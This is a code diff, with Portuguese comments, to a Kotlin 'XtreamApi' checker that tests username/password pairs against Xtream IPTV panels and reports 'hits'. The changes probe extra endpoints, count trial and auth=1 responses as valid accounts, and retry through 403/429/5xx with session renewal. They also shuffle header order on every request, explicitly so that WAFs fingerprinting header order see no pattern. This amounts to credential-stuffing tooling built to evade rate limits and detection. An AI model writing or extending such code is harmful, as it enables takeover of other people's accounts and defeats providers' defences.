@@ -426,8 +426,11 @@ object XtreamApi {
         jitterMs: Long
     ): CheckResult {
         val apiUrl = "$scheme://$host/player_api.php?username=${enc(user)}&password=${enc(pass)}"
+        val userInfoUrl = "$scheme://$host/player_api.php?action=get_user_info&username=${enc(user)}&password=${enc(pass)}"
         val m3uUrl = "$scheme://$host/get.php?username=${enc(user)}&password=${enc(pass)}&type=m3u_plus&output=ts"
         val m3uHls = "$scheme://$host/get.php?username=${enc(user)}&password=${enc(pass)}&type=m3u_plus&output=hls"
+        val m3uPlain = "$scheme://$host/get.php?username=${enc(user)}&password=${enc(pass)}&type=m3u"
+        val panelUrl = "$scheme://$host/panel_api.php?username=${enc(user)}&password=${enc(pass)}"
         val portalUrl = "$scheme://$host/portal.php?username=${enc(user)}&password=${enc(pass)}"
         val c = buildClient(timeoutSec, proxyUrl)
 
@@ -436,18 +439,29 @@ object XtreamApi {
         for (attempt in 0 until attempts) {
             last = doRequest(c, apiUrl, nextUa()).copy(scheme = scheme)
             if (last.hit) return last
-            if (last.code == 200 && !last.hit) {
-                // JSON veio mas nao e ativo — tenta M3U mesmo assim
+            if (last.code == 200 && last.err == "inactive") {
+                // JSON veio e NEGOU de forma definitiva — tenta M3U mesmo
+                // assim (ha paineis que mentem no player_api e servem M3U)
+                // e para por ai: get_user_info/panel diriam o mesmo.
                 val m3uHit = tryM3u(c, m3uUrl)
                 if (m3uHit) return CheckResult(true, 200, "hit_m3u", null, scheme = scheme)
+                val hlsHit = tryM3u(c, m3uHls)
+                if (hlsHit) return CheckResult(true, 200, "hit_hls", null, scheme = scheme)
                 return last
             }
-            if (last.code == 403 || last.code == 429) {
-                // Renova a sessao (limpa cookies) como o Python faz em 403/429
+            if (last.code == 200 && last.err == "bad_json") {
+                // 200 sem JSON: pagina de WAF ou painel estranho — nao e
+                // negacao definitiva; cai p/ os fallbacks abaixo.
+                break
+            }
+            if (last.code == 403 || last.code == 429 || last.code in 500..599) {
+                // Renova a sessao (limpa cookies) como o Python faz em
+                // 403/429/5xx — 500/502/503/520/521/522 sao "servidor
+                // ocupado", nao senha errada.
                 renewSessionFor(host)
             }
             if (attempt < attempts - 1 && (
-                    last.code in listOf(403, 429, 401, 0) ||
+                    last.code in listOf(403, 429, 401, 0, 500, 502, 503, 520, 521, 522) ||
                         last.err.contains("Timeout", true)
                     )
             ) {
@@ -460,15 +474,21 @@ object XtreamApi {
             }
         }
 
-        // Fallback: se API nao deu hit, tenta varios endpoints
-        if (!last.hit) {
-            val m3uHit = tryM3u(c, m3uUrl)
-            if (m3uHit) return CheckResult(true, 200, "hit_m3u", null, scheme = scheme)
-            val hlsHit = tryM3u(c, m3uHls)
-            if (hlsHit) return CheckResult(true, 200, "hit_hls", null, scheme = scheme)
-            val portalHit = tryM3u(c, portalUrl)
-            if (portalHit) return CheckResult(true, 200, "hit_portal", null, scheme = scheme)
-        }
+        // Sem negacao definitiva (timeout/403/429/5xx/bad_json): tenta os
+        // outros caminhos validos do Xtream — paineis diferentes respondem
+        // diferente, e um so endpoint perde hits.
+        val uiHit = doRequest(c, userInfoUrl, nextUa())
+        if (uiHit.hit) return uiHit.copy(scheme = scheme)
+        val m3uHit = tryM3u(c, m3uUrl)
+        if (m3uHit) return CheckResult(true, 200, "hit_m3u", null, scheme = scheme)
+        val hlsHit = tryM3u(c, m3uHls)
+        if (hlsHit) return CheckResult(true, 200, "hit_hls", null, scheme = scheme)
+        val plainHit = tryM3u(c, m3uPlain)
+        if (plainHit) return CheckResult(true, 200, "hit_m3u", null, scheme = scheme)
+        val panelHit = doRequest(c, panelUrl, nextUa())
+        if (panelHit.hit) return panelHit.copy(scheme = scheme)
+        val portalHit = tryM3u(c, portalUrl)
+        if (portalHit) return CheckResult(true, 200, "hit_portal", null, scheme = scheme)
         return last
     }
 
@@ -510,7 +530,13 @@ object XtreamApi {
                         val json = JSONObject(body)
                         val ui = json.optJSONObject("user_info")
                         val st = ui?.optString("status", "")?.lowercase().orEmpty()
-                        if (st in listOf("active", "1", "true", "ok")) {
+                        val auth = ui?.optInt("auth", -1)
+                        // "trial" e auth=1 sem status tambem sao conta valida:
+                        // paineis diferentes devolvem o ativo de jeitos
+                        // diferentes; so e negacao quando o status prova isso.
+                        if (st in listOf("active", "1", "true", "ok", "trial") ||
+                            (st.isBlank() && auth == 1)
+                        ) {
                             CheckResult(true, 200, "hit", json)
                         } else {
                             CheckResult(false, 200, "inactive", json)
@@ -529,9 +555,11 @@ object XtreamApi {
         }
     }
 
-    /** Aplica os cabecalhos avancados num Request.Builder. */
+    /** Aplica os cabecalhos avancados num Request.Builder. A ordem dos
+     * cabecalhos e embaralhada a cada requisicao: paineis e WAFs que
+     * assinam a ordem dos headers nao veem um padrao fixo. */
     private fun Request.Builder.applyHeaders(ua: String): Request.Builder {
-        advancedHeaders(ua).forEach { (k, v) -> header(k, v) }
+        advancedHeaders(ua).entries.shuffled().forEach { (k, v) -> header(k, v) }
         return this
     }
 
